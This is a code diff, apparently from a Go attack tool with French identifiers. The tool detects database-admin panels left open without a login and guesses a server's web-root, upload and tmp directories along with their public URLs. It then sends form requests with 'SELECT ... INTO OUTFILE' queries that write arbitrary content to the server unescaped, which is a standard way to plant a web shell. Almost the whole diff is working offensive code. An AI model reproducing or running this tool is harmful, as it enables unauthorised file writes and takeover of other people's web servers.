@@ -25,20 +25,32 @@ func Ouvert(corps []byte) bool {
 	return len(corps) > 0 && marque.Match(corps) && !champLogin.Match(corps)
 }
 
-// Dossiers renvoie les chemins absolus plausibles du repertoire web.
-func Dossiers(hote string) []string {
+// Cible associe un dossier absolu a son prefixe d'URL public.
+type Cible struct {
+	Absolu string
+	Url    string
+}
+
+// Dossiers renvoie les couples dossier public/URL plausibles.
+func Dossiers(hote string) []Cible {
 	label := strings.Split(hote, ".")[0]
 	compact := strings.ReplaceAll(hote, ".", "")
-	return []string{
+	bases := []string{
 		"/var/www/html/",
 		"/var/www/" + hote + "/",
 		"/var/www/vhosts/" + hote + "/httpdocs/",
 		"/home/" + label + "/public_html/",
-		"/home/" + label + "/domains/" + hote + "/public_html/",
-		"/home/" + label + "/domains/" + hote + "/public_html/",
+		"/home/" + hote + "/public_html/",
 		"/home/" + label + "/domains/" + hote + "/public_html/",
 		"/home/" + compact + "/public_html/",
 	}
+	cibles := make([]Cible, 0, len(bases)*3)
+	for _, base := range bases {
+		cibles = append(cibles, Cible{Absolu: base, Url: "/"})
+		cibles = append(cibles, Cible{Absolu: base + "uploads/", Url: "/uploads/"})
+		cibles = append(cibles, Cible{Absolu: base + "tmp/", Url: "/tmp/"})
+	}
+	return cibles
 }
 
 // echapperPrepare double les caracteres sensibles pour une chaine SQL.
@@ -64,7 +76,7 @@ func Ecrire(ctx context.Context, page, dossier, nom string, contenu []byte) erro
 	if trouve := champJeton.FindSubmatch(corps); len(trouve) > 1 {
 		jeton = string(trouve[1])
 	}
-	requete := fmt.Sprintf("SELECT '%s' INTO OUTFILE '%s%s'", echapperPrepare(contenu), dossier, nom)
+	requete := fmt.Sprintf("SELECT '%s' INTO OUTFILE '%s%s' FIELDS ESCAPED BY ''", echapperPrepare(contenu), dossier, nom)
 	formulaire := url.Values{
 		"auth[driver]": {"server"},
 		"sql":          {requete},
